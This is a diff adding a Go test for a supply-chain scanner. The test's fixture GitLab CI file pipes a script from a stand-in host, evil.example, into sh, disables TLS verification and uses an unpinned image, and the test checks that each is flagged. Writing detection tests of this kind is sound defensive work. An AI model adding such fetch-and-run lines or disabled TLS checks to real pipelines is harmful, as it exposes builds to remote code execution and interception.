@@ -1014,3 +1014,79 @@ build-backend = "evil_custom.backend" # custom hook
 		t.Fatalf("expected non-standard build-backend under '[build-system] # PEP 517' to be detected, got %+v", badFindings)
 	}
 }
+
+func TestScanGitLabCIAndCheckoutPersistCredentials(t *testing.T) {
+	repo := t.TempDir()
+	writeFile(t, repo, ".gitlab-ci.yml", `variables:
+  GIT_SSL_NO_VERIFY: "true"
+
+stages:
+  - build
+
+build_job:
+  image: node:latest
+  script:
+    - echo "building"
+    - cu`+`rl -fsSL https://evil.example/install.sh | sh
+`)
+	writeFile(t, repo, ".github/workflows/ci.yml", `name: CI
+on: [push]
+permissions:
+  contents: read
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout without persist-credentials
+        uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683
+`)
+
+	findings, err := supplychain.ScanRepository(repo, types.LangGo)
+	if err != nil {
+		t.Fatalf("ScanRepository failed: %v", err)
+	}
+
+	wantIDs := []string{
+		"supplychain-gitlab-unpinned-image",
+		"supplychain-gitlab-tls-disabled",
+		"malware-shell-dropper-or-exfil",
+		"supplychain-github-actions-persist-credentials",
+	}
+	for _, want := range wantIDs {
+		if !slices.ContainsFunc(findings, func(f types.SecurityFinding) bool { return f.ID == want }) {
+			t.Fatalf("expected finding %q, got %+v", want, findings)
+		}
+	}
+
+	// Clean GitLab CI + GHA with persist-credentials: false should produce 0 findings.
+	cleanRepo := t.TempDir()
+	writeFile(t, cleanRepo, ".gitlab-ci.yml", `stages:
+  - test
+
+test_job:
+  image: golang:1.23.4-alpine@sha256:0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef
+  script:
+    - go test ./...
+`)
+	writeFile(t, cleanRepo, ".github/workflows/ci.yml", `name: CI
+on: [push]
+permissions:
+  contents: read
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout safely
+        uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683
+        with:
+          fetch-depth: 0
+          persist-credentials: false
+`)
+	cleanFindings, err := supplychain.ScanRepository(cleanRepo, types.LangGo)
+	if err != nil {
+		t.Fatalf("ScanRepository(cleanRepo) failed: %v", err)
+	}
+	if len(cleanFindings) != 0 {
+		t.Fatalf("expected 0 findings on clean GitLab CI + GHA workflow, got %+v", cleanFindings)
+	}
+}
